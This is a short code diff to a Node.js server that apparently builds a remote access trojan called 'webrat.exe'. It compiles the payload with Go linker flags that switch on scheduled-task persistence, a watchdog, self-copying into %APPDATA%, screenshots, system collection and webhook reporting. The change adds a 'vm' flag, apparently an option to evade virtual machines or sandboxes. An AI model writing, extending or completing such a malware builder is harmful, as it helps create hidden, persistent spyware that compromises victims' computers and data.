@@ -674,6 +674,7 @@ const server = http.createServer(async (req, res) => {
     const copy = b.copy ? '1' : '0';
     const copyDir = String(b.copydir || '%APPDATA%').replace(/[^\w%\\.:/-]+/g, '').slice(0, 120) || '%APPDATA%';
     const copyName = safeName(b.copyname) || 'webrat.exe';
+    const vm = b.vm ? '1' : '0';
 
     let icon = null;
     const iconB64 = String(b.icon || '');
@@ -708,6 +709,7 @@ const server = http.createServer(async (req, res) => {
         `-X main.schtask=${schtask}`, `-X main.taskName=${taskName}`,
         `-X main.wd=${wd}`, `-X main.wdName=${wdName}`,
         `-X main.copyOn=${copy}`, `-X main.copyDir=${copyDir}`, `-X main.copyName=${copyName}`,
+        `-X main.vm=${vm}`,
         `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
